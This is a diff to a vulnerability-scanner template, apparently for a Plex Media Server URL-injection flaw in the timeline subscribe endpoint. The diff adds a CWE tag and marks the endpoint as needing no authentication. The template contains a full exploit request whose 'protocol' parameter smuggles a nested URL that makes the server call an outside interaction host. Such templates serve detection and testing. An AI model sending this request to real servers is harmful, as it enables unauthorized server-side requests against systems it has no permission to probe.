@@ -10,7 +10,6 @@ info:
     - plex_media_server
   type: CVE
   cve: CVE-2026-96654
-  cwe: CWE-84
   cvss:
     score: "6.5"
     severity: medium
@@ -41,8 +40,10 @@ info:
 vulnerabilities:
   - id: searchone_url_injection
     name: "Plex searchOne identifier URL injection via companion timeline subscribe"
+    cwe: CWE-84
     endpoint: /player/timeline/subscribe
     method: GET
+    auth_required: false
     request: |
       GET /player/timeline/subscribe?deviceClass=pc&protocolCapabilities=playback&protocolVersion=1&protocol=http%3A%2F%2F127.0.0.1%3A32400%2Fsystem%2Fagents%2Fz%2FsearchOne%3FmediaType%3D1%26lang%3Den%26identifier%3Dcom.plexapp.agents.thetvdb%252Ffunction%252FGetResultFromNetwork%253Furl%253Dhttp%253A%252F%252F{{interactsh-url}}%2523&port=1337&commandID=1&X-Plex-Target-Client-Identifier={{cid}} HTTP/1.1
       Host: {{Hostname}}
